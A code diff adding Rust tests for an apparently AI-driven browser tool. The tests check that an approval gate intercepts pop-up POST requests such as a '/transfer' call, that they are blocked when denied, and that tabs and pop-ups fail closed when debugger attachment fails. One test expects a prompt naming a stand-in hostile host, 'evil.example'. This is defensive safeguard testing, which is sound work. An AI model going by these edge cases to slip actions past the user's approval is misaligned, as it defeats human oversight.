+        let (_result, prompts) = call_with_answers(
+            &rd,
+            &ad,
+            &channel,
+            "turn-1",
+            "browser_click",
+            json!({"ref": next, "element": "Next"}),
+            |_| "once",
+        );
+        assert!(
+            prompts.iter().any(|p| p.contains("evil.example")),
+            "{prompts:?}"
+        );
+        let cont = calls(&recorded, "Fetch.continueRequest");
+        assert!(
+            cont.iter()
+                .any(|p| p["requestId"] == "popup-req-popup-1-session"),
+            "{cont:?}"
+        );
+        // The pop-up's interception went back to documents only with the window.
+        let popup_enables: Vec<Value> = recorded
+            .lock()
+            .unwrap()
+            .iter()
+            .filter(|(sid, m, _)| sid.as_deref() == Some("popup-1-session") && m == "Fetch.enable")
+            .map(|(_, _, p)| p.clone())
+            .collect();
+        assert!(popup_enables.len() >= 2, "{popup_enables:?}");
+        assert!(
+            popup_enables.last().unwrap()["patterns"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .all(|pattern| pattern["resourceType"] == "Document")
+        );
+    }
+
+    #[test]
+    fn a_popups_first_same_origin_post_after_an_unclassified_click_asks_the_mutation_gate() {
+        let (rd, ad, state, recorded, _dir, channel, _turn) = mutation_fixture();
+        state.lock().unwrap().click_popups.insert(
+            13,
+            vec![popup("popup-1", "POST", "http://127.0.0.1:8080/transfer")],
+        );
+        let next = ref_of(&rd, &ad, &channel, "button \"Next\"");
+        let (result, prompts) = call_with_answers(
+            &rd,
+            &ad,
+            &channel,
+            "turn-1",
+            "browser_click",
+            json!({"ref": next, "element": "Next"}),
+            |_| "deny",
+        );
+        assert!(
+            prompts
+                .iter()
+                .any(|p| p.contains("POST http://127.0.0.1:8080/transfer")),
+            "the mutation gate was never asked: {prompts:?}"
+        );
+        assert_eq!(result["result"]["isError"], true, "{result}");
+        let id = "popup-req-popup-1-session";
+        assert!(
+            calls(&recorded, "Fetch.failRequest")
+                .iter()
+                .any(|p| p["requestId"] == id)
+        );
+        assert!(
+            !calls(&recorded, "Fetch.continueRequest")
+                .iter()
+                .any(|p| p["requestId"] == id),
+            "an unapproved POST left the browser"
+        );
+    }
+
+    #[test]
+    fn a_popups_first_same_origin_post_continues_only_after_the_mutation_gate_approves() {
+        let (rd, ad, state, recorded, _dir, channel, _turn) = mutation_fixture();
+        state.lock().unwrap().click_popups.insert(
+            13,
+            vec![popup("popup-1", "POST", "http://127.0.0.1:8080/transfer")],
+        );
+        let next = ref_of(&rd, &ad, &channel, "button \"Next\"");
+        let (_result, prompts) = call_with_answers(
+            &rd,
+            &ad,
+            &channel,
+            "turn-1",
+            "browser_click",
+            json!({"ref": next, "element": "Next"}),
+            |_| "once",
+        );
+        assert!(
+            prompts
+                .iter()
+                .any(|p| p.contains("POST http://127.0.0.1:8080/transfer")),
+            "{prompts:?}"
+        );
+        assert!(
+            calls(&recorded, "Fetch.continueRequest")
+                .iter()
+                .any(|p| p["requestId"] == "popup-req-popup-1-session")
+        );
+    }
+
+    #[test]
+    fn a_failed_auto_attach_fails_closed_and_closes_the_new_tab() {
+        let (rd, ad, state, recorded, _dir, channel, _turn) = mutation_fixture();
+        state
+            .lock()
+            .unwrap()
+            .refuse_auto_attach
+            .insert("agent-target-1".to_owned());
+        let opened = run_single_tool(
+            Arc::clone(&rd),
+            Arc::clone(&ad),
+            &channel,
+            "turn-1",
+            "browser_tabs",
+            json!({"action": "new"}),
+        );
+        assert_eq!(opened["result"]["isError"], true, "{opened}");
+        assert!(
+            calls(&recorded, "Target.closeTarget")
+                .iter()
+                .any(|p| p["targetId"] == "agent-target-1")
+        );
+    }
+
+    #[test]
+    fn a_popup_whose_auto_attach_fails_is_closed_unresumed() {
+        let (rd, ad, state, recorded, _dir, channel, _turn) = mutation_fixture();
+        {
+            let mut st = state.lock().unwrap();
+            st.refuse_auto_attach.insert("popup-1".to_owned());
+            st.click_popups.insert(
+                13,
+                vec![popup("popup-1", "GET", "http://127.0.0.1:8080/notes")],
+            );
+        }
+        let next = ref_of(&rd, &ad, &channel, "button \"Next\"");
+        let _ = call_with_answers(
+            &rd,
+            &ad,
+            &channel,
+            "turn-1",
+            "browser_click",
+            json!({"ref": next, "element": "Next"}),
+            |_| "once",
+        );
+        assert!(
+            calls(&recorded, "Target.closeTarget")
+                .iter()
+                .any(|p| p["targetId"] == "popup-1")
+        );
+        assert!(
+            !recorded
+                .lock()
+                .unwrap()
+                .iter()
+                .any(|(sid, m, _)| sid.as_deref() == Some("popup-1-session")
+                    && m == "Runtime.runIfWaitingForDebugger")
+        );
+    }
+
     #[test]
     fn a_pause_on_an_unknown_session_fails_closed() {
         let (rd, ad, state, recorded, _dir, channel, _turn) = mutation_fixture();
@@ -6723,11 +7506,13 @@ mod tests {
         );
         assert_eq!(result["result"]["isError"], false, "{result}");
         let seen = recorded.lock().unwrap();
-        assert!(seen.iter().any(|(sid, m, p)| {
-            sid.as_deref() == Some("unknown-session")
-                && m == "Fetch.failRequest"
-                && p["requestId"] == "req-13-0"
-        }));
+        // A pause in a session the agent does not own is dropped at the transport: nothing is
+        // ever written to that session (`BU13`).
+        assert!(
+            !seen
+                .iter()
+                .any(|(sid, _, _)| sid.as_deref() == Some("unknown-session"))
+        );
     }
 
     #[test]
